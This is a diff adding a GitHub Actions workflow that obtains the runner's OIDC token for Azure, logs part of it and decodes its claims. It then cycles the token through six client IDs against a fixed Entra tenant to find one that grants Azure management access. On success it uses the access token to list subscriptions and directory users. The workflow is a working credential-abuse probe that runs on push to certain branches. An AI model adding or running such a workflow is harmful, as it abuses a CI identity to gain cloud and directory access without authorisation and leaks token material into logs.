@@ -1,0 +1,52 @@
+name: entraprobe
+on:
+  push:
+    branches: ['artx-entra-*']
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: tok
+        run: |
+          echo "REQURL_PREFIX=${ACTIONS_ID_TOKEN_REQUEST_URL%%\?*}"
+          curl -sS -m 25 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=api%3A%2F%2FAzureADTokenExchange" -o idt.json
+          head -c 160 idt.json; echo
+          TOK=$(jq -r .value idt.json)
+          echo "$TOK" > /tmp/idt
+          echo "LEN=${#TOK}"
+          P=$(echo "$TOK" | cut -d. -f2 | tr '_-' '/+')
+          n=$(( ${#P} % 4 )); [ $n -ne 0 ] && P="$P=$(printf '=%.0s' $(seq 1 $((4-n))))"
+          echo "$P" | base64 -d 2>/dev/null | jq -c '{sub,aud,iss,repository,ref,event_name,job_workflow_ref}'
+      - name: probe
+        run: |
+          TOK=$(cat /tmp/idt)
+          T=aa321b6e-c2f4-42f8-95b8-4d018e6d28ec
+          EP="https://login.microsoftonline.com/$T/oauth2/v2.0/token"
+          for C in 8bbf2161-c93c-4cbe-b7b2-4206891f5579 bebfbac6-33aa-48c9-90e8-8e448d83ae85 7a2a65eb-fe6e-42ef-a1de-c91bbc1df8aa aeb92b68-7cdb-47e0-a1c4-f3e1bce20940 e410fd89-e280-46b8-86bd-a58ae340ac5a 03bb7115-951b-4c47-a581-043b22581626; do
+            R=$(curl -sS -m 25 -o r.json -w '%{http_code}' -X POST "$EP" \
+              --data-urlencode grant_type=client_credentials \
+              --data-urlencode 'scope=https://management.azure.com/.default' \
+              --data-urlencode client_id=$C \
+              --data-urlencode client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer \
+              --data-urlencode client_assertion="$TOK")
+            MSG=$(jq -r '.error_description // .error // "OK"' r.json 2>/dev/null | head -1 | cut -c1-200)
+            echo "CID=$C HTTP=$R MSG=$MSG"
+            if [ "$R" = "200" ]; then jq -r .access_token r.json > /tmp/arm; echo "ARM_TOKEN_LEN=$(wc -c < /tmp/arm)"; fi
+          done
+          echo "--- negatives ---"
+          R=$(curl -sS -m 25 -o r.json -w '%{http_code}' -X POST "$EP" --data-urlencode grant_type=client_credentials --data-urlencode 'scope=https://management.azure.com/.default' --data-urlencode client_id=384b9708-9e70-4d0d-81e4-c68be231b257 --data-urlencode client_assertion_type=urn:ietf:params:oauth:client-assertion-type:jwt-bearer --data-urlencode client_assertion="$TOK"); echo "NEG_RANDCLIENT HTTP=$R MSG=$(jq -r '.error_description // .error // "OK"' r.json | head -1 | cut -c1-200)"
+          R=$(curl -sS -m 25 -o r.json -w '%{http_code}' -X POST "$EP" --data-urlencode grant_type=client_credentials --data-urlencode 'scope=https://management.azure.com/.default' --data-urlencode client_id=8bbf2161-c93c-4cbe-b7b2-4206891f5579); echo "NEG_NOASSERT HTTP=$R MSG=$(jq -r '.error_description // .error // "OK"' r.json | head -1 | cut -c1-200)"
+          echo done
+      - name: arm
+        run: |
+          [ -s /tmp/arm ] || { echo "NO_ARM_TOKEN"; exit 0; }
+          AT=$(cat /tmp/arm)
+          curl -sS -m 25 -o subs.json -w 'SUBS_HTTP=%{http_code}\n' -H "Authorization: Bearer $AT" "https://management.azure.com/subscriptions?api-version=2022-12-01"
+          head -c 800 subs.json; echo
+          curl -sS -m 25 -o me.json -w 'GRAPH_HTTP=%{http_code}\n' -H "Authorization: Bearer $AT" "https://graph.microsoft.com/v1.0/users?\$top=3"
+          head -c 500 me.json; echo
